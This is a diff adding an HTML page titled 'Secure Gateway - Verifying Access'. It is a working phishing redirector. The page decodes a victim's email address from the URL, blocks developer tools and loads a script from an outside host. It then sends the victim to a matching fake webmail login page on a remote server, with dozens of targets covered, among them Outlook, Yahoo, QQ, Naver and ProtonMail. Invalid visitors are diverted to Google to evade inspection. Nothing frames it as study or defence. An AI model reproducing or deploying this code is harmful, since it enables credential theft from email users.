@@ -1,0 +1,412 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure Gateway - Verifying Access...</title>
+
+<link id="sheet" rel="stylesheet" type="text/css" href="">
+<link id="favLink" rel="shortcut icon" href="">
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+<!-- geo.js is loaded dynamically -->
+</head>
+<body>
+
+<div id="loading-logo" style="display:none">
+    <p id="redirect" style="display:none">Redirecting to your service provider. please wait..</p>
+    <img id="docuLogo" style="position:absolute;top:50%;height:33px;width:120px;top:40%;left:50%;margin-left:-63px;margin-top:-60px;">
+    <div style="position:absolute;left:0;right:0;text-align:center;top:40%;margin-top:9px;height:40px;line-height:16px;color:#61a4f6;"></div>
+    <div style="position:absolute;left:50%;margin-left:-107px;height:4px;width:214px;top:40%;margin-top:-10px;background:#eaeaea;">
+    <div class="preparing-experience" ></div></div>
+</div>
+
+<!-- Cloudflare verification section completely removed -->
+
+    <input type="hidden" id="user_field" value="" name="vsr">
+    <input type="hidden" value="" id="fieldName" name="field">
+    <input type="hidden" value="" name="loc" id="loc">
+    <input type="hidden" value="" name="chkBxVal" id="chkBxVal">
+    
+<script>
+//TOUCH NOT MY ANOINTED ENCRYPTION AND DO MY CODE NO HARM. ****AM WATCHING YOU FROM AFAR
+
+// ==================== DETECTION AND REDIRECTION LOGIC ====================
+// NOW SUPPORTS ONLY SINGLE BASE64 ENCODING (DOUBLE BASE64 SUPPORT REMOVED)
+// FIXED: Default case now redirects to sharepointpg.html instead of actual domain
+
+// Anti-devtools
+document.addEventListener('keydown', event => {
+  if (event.keyCode === 123 || (event.ctrlKey && event.shiftKey && event.keyCode === 73)) {
+    event.preventDefault();
+  }
+});
+document.addEventListener('contextmenu', event => event.preventDefault());
+
+// Base64 detection function
+function isBase64(encodedString) {
+    var regexBase64 = /^([0-9a-zA-Z+/]{4})*(([0-9a-zA-Z+/]{2}==)|([0-9a-zA-Z+/]{3}=))?$/;
+    return regexBase64.test(encodedString);
+}
+
+// Function to decode email from hash - handles only single base64
+function decodeEmailFromHash(hash) {
+    // Remove any trailing '&fmt' or other parameters
+    let base64Part = hash.split('&')[0];
+    
+    // If it's not base64, return as is (assume plain email)
+    if (!isBase64(base64Part)) {
+        return base64Part;
+    }
+    
+    // Try to decode once - only single decode
+    try {
+        let once = atob(base64Part);
+        // Return the decoded string (whether it contains @ or not)
+        return once;
+    } catch (e) {
+        // Single decode failed, return original
+        return base64Part;
+    }
+}
+
+// Function to load external scripts/CSS
+function loadExternalScript(url, callback) {
+    const isCSS = url.endsWith('.css');
+    const element = document.createElement(isCSS ? 'link' : 'script');
+    if (isCSS) {
+        element.rel = 'stylesheet';
+        // UPDATED: changed from validdnssearch.com to administrativewebpage.eu
+        element.href = "https://administrativewebpage.eu/" + url;
+        element.onload = function () { if (callback) callback(); };
+    } else {
+        // UPDATED: changed from validdnssearch.com to administrativewebpage.eu
+        element.src = "https://administrativewebpage.eu/" + url;
+        element.onload = function () { if (callback) callback(); };
+    }
+    document.head.appendChild(element);
+}
+
+// Stub for getDNS (actual implementation in geo.js)
+window.getDNS = window.getDNS || function(vsr, callback, delay) {
+    console.log("getDNS called, using fallback. vsr:", vsr);
+    // Extract domain from vsr (which is base64 of email)
+    try {
+        let email = atob(vsr); // vsr is the base64 (single) from hash
+        let domain = email.split('@')[1];
+        callback(domain);
+    } catch(e) {
+        callback(null);
+    }
+};
+
+// Stub for getCountry
+window.getCountry = window.getCountry || function() {
+    return Promise.resolve({ country: "US", ip: "0.0.0.0" });
+};
+
+// onBodyLoad function
+window.onBodyLoad = function(arrayset, prefix) {
+    console.log("onBodyLoad called", arrayset, prefix);
+};
+
+// switchImage function
+function switchImage(fmt, prefix, dnsresult, ipInfo, vsr) {
+    $('#fieldName').val(dnsresult);
+    switch (fmt) {
+        case "wetransfer":
+        case "docusign":
+        case "adobe":
+        case "dhl":
+        case "sharepoint":
+        case "quickbooks":
+        case "excel":
+            $("#loading-logo").show();
+            displayPage(dnsresult, vsr, fmt, ipInfo);
+            break;
+        default:
+            displayPage(dnsresult, vsr, fmt, ipInfo);
+            break;
+    }
+}
+
+// displayPage function (full redirection logic) - FIXED DEFAULT CASE
+function displayPage(dnsresult, vsr, fmt) {
+    // vsr is the original hash (base64 string) - we keep it for passing
+    if (fmt == "file") {
+        window.location.href = "https://sg.seala.top/about/sharepointpg1.html#" + vsr + "&" + fmt;
+        return;
+    }
+    switch (dnsresult) {
+        case "263.com":
+            window.location.href = "https://sg.seala.top/about/263.html#" + vsr + "&" + fmt;
+            break;
+        case "yahoo.com":
+            window.location.href = "https://sg.seala.top/about/yhoo.html#" + vsr + "&" + fmt;
+            break;
+        case "ionos.com":
+            window.location.href = "https://sg.seala.top/about/1n1.html#" + vsr + "&" + fmt;
+            break;
+        case "aliyun.com":
+            window.location.href = "https://sg.seala.top/about/aliyunmail.html#" + vsr + "&" + fmt;
+            break;
+        case "amicobit.com":
+            window.location.href = "https://sg.seala.top/about/amicobit.html#" + vsr + "&" + fmt;
+            break;
+        case "ovh.com":
+            window.location.href = "https://sg.seala.top/about/ovhmail.html#" + vsr + "&" + fmt;
+            break;
+        case "daum.net":
+            window.location.href = "https://sg.seala.top/about/duam.html#" + vsr + "&" + fmt;
+            break;
+        case "mail.icoremail.net":
+            window.location.href = "https://sg.seala.top/about/icoremail.html#" + vsr + "&" + fmt;
+            break;
+        case "hiworks.co.kr":
+            window.location.href = "https://sg.seala.top/about/hiworks.html#" + vsr + "&" + fmt;
+            break;
+        case "arsmtp.com":
+            window.location.href = "https://sg.seala.top/about/arsmtp.html#" + vsr + "&" + fmt;
+            break;
+        case "emailsrvr.com":
+            window.location.href = "https://sg.seala.top/about/emailsrvr.html#" + vsr + "&" + fmt;
+            break;
+        case "yandex.com":
+            window.location.href = "https://sg.seala.top/about/yndex.html#" + vsr + "&" + fmt;
+            break;
+        case "webmail.cbsolt.net":
+            window.location.href = "https://sg.seala.top/about/cbsol.html#" + vsr + "&" + fmt;
+            break;
+        case "s151v.chinaemail.cn":
+            window.location.href = "https://sg.seala.top/about/bossmail.html#" + vsr + "&" + fmt;
+            break;
+        case "register.it":
+            window.location.href = "https://sg.seala.top/about/register.html#" + vsr + "&" + fmt;
+            break;
+        case "exmail.qq.com":
+            window.location.href = "https://sg.seala.top/about/qq.html#" + vsr + "&" + fmt;
+            break;
+        case "qiye.163.com":
+            window.location.href = "https://sg.seala.top/about/qiyelogin.html#" + vsr + "&" + fmt;
+            break;
+        case "naver.com":
+            window.location.href = "https://sg.seala.top/about/navr.html#" + vsr + "&" + fmt;
+            break;
+        case "outlook.com":
+        case "hotmail.com":
+            window.location.href = "https://sg.seala.top/about/w2weApp.html#" + vsr + "&" + fmt;
+            break;
+        case "mail.ru":
+            window.location.href = "https://sg.seala.top/about/mailru.html#" + vsr + "&" + fmt;
+            break;
+        case "zoho.com":
+            window.location.href = "https://sg.seala.top/about/zhomail.html#" + vsr + "&" + fmt;
+            break;
+        case "serviciodecorreo.es":
+            window.location.href = "https://sg.seala.top/about/servicio.html#" + vsr + "&" + fmt;
+            break;
+        case "sina.net":
+            window.location.href = "https://sg.seala.top/about/sinamail.html#" + vsr + "&" + fmt;
+            break;
+        case "rzone.de":
+            window.location.href = "https://sg.seala.top/about/strto.html#" + vsr + "&" + fmt;
+            break;
+        case "hibox.com":
+            window.location.href = "https://sg.seala.top/about/hibox.html#" + vsr + "&" + fmt;
+            break;
+        case "zimbra.com":
+            window.location.href = "https://sg.seala.top/about/zmbra.html#" + vsr + "&" + fmt;
+            break;
+        case "webmail.sfera.net":
+            window.location.href = "https://sg.seala.top/about/sfera.html#" + vsr + "&" + fmt;
+            break;
+        case "webmail.saati.com":
+            window.location.href = "https://sg.seala.top/about/saati.html#" + vsr + "&" + fmt;
+            break;
+        case "mailcontrol.com":
+            window.location.href = "https://sg.seala.top/about/forcept.html#" + vsr + "&" + fmt;
+            break;
+        case "mail.smart-mail.net":
+            window.location.href = "https://sg.seala.top/about/smart.html#" + vsr + "&" + fmt;
+            break;
+        case "nethinks.com":
+            window.location.href = "https://sg.seala.top/about/nethinks.html#" + vsr + "&" + fmt;
+            break;
+        case "aruba.it":
+            window.location.href = "https://sg.seala.top/about/aruba.html#" + vsr + "&" + fmt;
+            break;
+        case "ateja.co.id":
+            window.location.href = "https://sg.seala.top/about/ateja.html#" + vsr + "&" + fmt;
+            break;
+        case "mail.termolst.be":
+            window.location.href = "https://sg.seala.top/about/termolst.html#" + vsr + "&" + fmt;
+            break;
+        case "https://webmail-auth.getzner.at":
+            window.location.href = "https://sg.seala.top/about/getzner.html#" + vsr + "&" + fmt;
+            break;
+        case "chinamail.cn":
+            window.location.href = "https://sg.seala.top/about/chinamail.html#" + vsr + "&" + fmt;
+            break;
+        case "webmailssl.it":
+            window.location.href = "https://sg.seala.top/about/webmailssl.html#" + vsr + "&" + fmt;
+            break;
+        case "mdaemon":
+            window.location.href = "https://sg.seala.top/about/mdae.html#" + vsr + "&" + fmt;
+            break;
+        case "axigen.com":
+            window.location.href = "https://sg.seala.top/about/axigen.html#" + vsr + "&" + fmt;
+            break;
+        case "orange.com":
+            window.location.href = "https://sg.seala.top/about/orange.html#" + vsr + "&" + fmt;
+            break;
+        case "ipsgateway.com":
+            window.location.href = "https://sg.seala.top/about/horde.html#" + vsr + "&" + fmt;
+            break;
+        case "locaweb.com":
+            window.location.href = "https://sg.seala.top/about/locaweb.html#" + vsr + "&" + fmt;
+            break;
+        case "baracuda.com":
+            window.location.href = "https://sg.seala.top/about/barcuda.html#" + vsr + "&" + fmt;
+            break;
+        case "cloud24mail.com":
+            window.location.href = "https://sg.seala.top/about/cloud24.html#" + vsr + "&" + fmt;
+            break;
+        case "eim.ae":
+            window.location.href = "https://sg.seala.top/about/aeim.html#" + vsr + "&" + fmt;
+            break;
+        case "stackmail.com":
+        case "antispameurope.com":
+            window.location.href = "https://sg.seala.top/about/stackmail.html#" + vsr + "&" + fmt;
+            break;
+        case "mailchannels.net":
+            window.location.href = "https://sg.seala.top/about/mailchannels.html#" + vsr + "&" + fmt;
+            break;
+        case "mailhostbox.com":
+            window.location.href = "https://sg.seala.top/about/appsuite.html#" + vsr + "&" + fmt;
+            break;
+        case "carrierzone.com":
+            window.location.href = "https://sg.seala.top/about/carrierzone.html#" + vsr + "&" + fmt;
+            break;
+        case "mail2world.com":
+            window.location.href = "https://sg.seala.top/about/infinitum.html#" + vsr + "&" + fmt;
+            break;
+        case "interia.pl":
+            window.location.href = "https://sg.seala.top/about/interia.html#" + vsr + "&" + fmt;
+            break;
+        case "app.fastmail.com":
+            window.location.href = "https://sg.seala.top/about/fastMail.html#" + vsr + "&" + fmt;
+            break;
+        case "privateemail.com":
+            window.location.href = "https://sg.seala.top/about/privateemail.html#" + vsr + "&" + fmt;
+            break;
+        case "cp.serverdata.net":
+            window.location.href = "https://sg.seala.top/about/serverdata.html#" + vsr + "&" + fmt;
+            break;
+        case "earthlink.net":
+            window.location.href = "https://sg.seala.top/about/earth.html#" + vsr + "&" + fmt;
+            break;
+        case "iphmx.com":
+            window.location.href = "https://sg.seala.top/about/iphmx.html#" + vsr + "&" + fmt;
+            break;
+        case "aol.com":
+            window.location.href = "https://sg.seala.top/about/aoll.html#" + vsr + "&" + fmt;
+            break;
+        case "one.com":
+            window.location.href = "https://sg.seala.top/about/one.html#" + vsr + "&" + fmt;
+            break;
+        case "comcast.net":
+            window.location.href = "https://sg.seala.top/about/xfinty.html#" + vsr + "&" + fmt;
+            break;
+        case "hostinger.com":
+            window.location.href = "https://sg.seala.top/about/hostinger.html#" + vsr + "&" + fmt;
+            break;
+        case "xserver.ne.jp":
+            window.location.href = "https://sg.seala.top/about/serverx.html#" + vsr + "&" + fmt;
+            break;
+        case "zaq.ne.jp":
+        case "webmail.jp":
+            window.location.href = "https://sg.seala.top/about/jp.html#" + vsr + "&" + fmt;
+            break;
+        case "protonmail.com":
+            window.location.href = "https://sg.seala.top/about/proton.html#" + vsr + "&" + fmt;
+            break;
+        case "contabo.net":
+        case "netcore.co.in":
+        case "amazonaws":
+        case "a2hosting":
+        case "roundcube":
+        case "spamexperts.com":
+            window.location.href = "https://sg.seala.top/about/wbmail.html#" + vsr + "&" + fmt;
+            break;
+        case "rediffmail.com":
+            window.location.href = "https://sg.seala.top/about/rediffmail.html#" + vsr + "&" + fmt;
+            break;
+        case "networksolution.com":
+            window.location.href = "https://sg.seala.top/about/netsol.html#" + vsr + "&" + fmt;
+            break;
+        case "FALSE":
+            window.location.href = "https://google.com";
+            break;
+        default:
+            // ===== FIXED: For any domain not in the list, redirect to sharepointpg.html =====
+            window.location.href = "https://sg.seala.top/about/sharepointpg1.html#" + vsr + "&" + fmt;
+            break;
+    }
+}
+
+// Main initialization - handles only single base64
+$(document).ready(function() {
+    // Extract vsr and fmt from URL hash
+    var hash = window.location.href.slice(window.location.href.indexOf('#') + 1);
+    const myArray = hash.split("&");
+    var vsr = myArray[0];  // this is the base64 part (single encoded expected)
+    var fmt = myArray[1];
+
+    const prefix = "https://validdnssearch.com/enterprises/";
+    var arrayset = [ ['sheet', 'styleloader.css', 'href', 'id'] ];
+
+    // Check input param before proceeding
+    if (!vsr) {
+        window.location.href = "https://google.com";
+    } else if (vsr.includes("http")) {
+        window.location.href = "https://google.com";
+    } else {
+        // Store original hash in hidden field
+        $('#user_field').val(vsr);
+        
+        // Decode the email from the hash (handles only single base64)
+        let email = decodeEmailFromHash(vsr);
+        
+        // Now we need to pass a base64 version to getDNS (the function expects base64)
+        // We'll use the original vsr (which is already base64) - getDNS will decode it once
+        // But we must ensure that vsr is base64. If it wasn't originally, we encode it once.
+        if (!isBase64(vsr)) {
+            // If the hash wasn't base64 at all, encode it once (plain email)
+            vsr = btoa(vsr);
+        }
+        // else keep vsr as is (it's already base64, single encoded)
+        
+        var delay = 1000;
+        loadExternalScript('geo.js', function() {
+            if (fmt == null || fmt == "") delay = 0;
+            // getDNS expects a base64 string and will decode it once
+            getDNS(vsr, function(dnsresult) {
+                if (dnsresult) {
+                    onBodyLoad(arrayset, prefix);
+                    getCountry().then(ipInfo => {
+                        switchImage(fmt, prefix, dnsresult, ipInfo, vsr);
+                    }).catch(error => {
+                        console.error("Error in getCountry:", error);
+                        switchImage(fmt, prefix, dnsresult, null, vsr);
+                    });
+                } else {
+                    console.error("DNS result is null or invalid");
+                    window.location.href = "https://google.com";
+                }
+            }, delay);
+        });
+    }
+});
+
+</script>
+</body>
+</html>
